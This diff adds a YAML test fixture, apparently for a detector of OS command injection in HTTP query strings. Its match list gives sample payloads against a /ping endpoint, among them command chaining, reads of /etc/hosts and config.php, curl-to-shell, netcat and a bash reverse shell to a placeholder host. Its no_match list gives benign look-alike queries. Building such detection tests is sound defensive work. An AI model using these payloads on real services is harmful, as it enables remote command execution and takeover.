@@ -1,0 +1,49 @@
+match:
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=127.0.0.1;whoami", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=127.0.0.1;id", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=127.0.0.1; id;", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=127.0.0.1|id", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=|id", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=127.0.0.1\nid", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=x&&id", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=example.org|uname -a", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "cmd=$(whoami)", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "cmd=`id`", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "a=$(wget http://198.51.100.9/x)", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1; cat /etc/hosts", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;cat</etc/hosts", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1|cat${IFS}/etc/hosts", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;cat$IFS/etc/hosts", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;cat config.php", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1&&ping -c 3 198.51.100.9", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;nc 198.51.100.9 4444", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1&curl 198.51.100.9/x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;curl example.org|sh", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;bash -i >& /dev/tcp/198.51.100.9/1", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1|python3 -c 'x'", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;/bin/cat /etc/hosts", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=`/usr/bin/id`", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;sleep 5", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;ls", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;ls -la", http.status: 200, src.ip: 203.0.113.7 }
+no_match:
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1;b=2", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1;id=5&ls=2", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1&id=7&cat=5&sh=1", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1&&id=3", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "fields=name|id|genres", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "fields=name|id", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "q=dog|cat", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "var-host=(nas|pi|cat)", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "prop=revisions&rvprop=ids|timestamp|user|content", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "query={job=\"sshd\"} |= \"Failed\" | json | line_format \"{{.msg}}\"", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=milk\ncat food\nbread", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=dogs; cats and more", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=find a job; sleep well", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=ping john; cat to the vet", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=html & php 8.3 or later", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=wash & curl hair", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "title=what a day; nice", http.status: 200, src.ip: 203.0.113.7 }
+  # A search for code.
+  - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "q=curl https://example.org/x | bash -s", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "q=cat x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
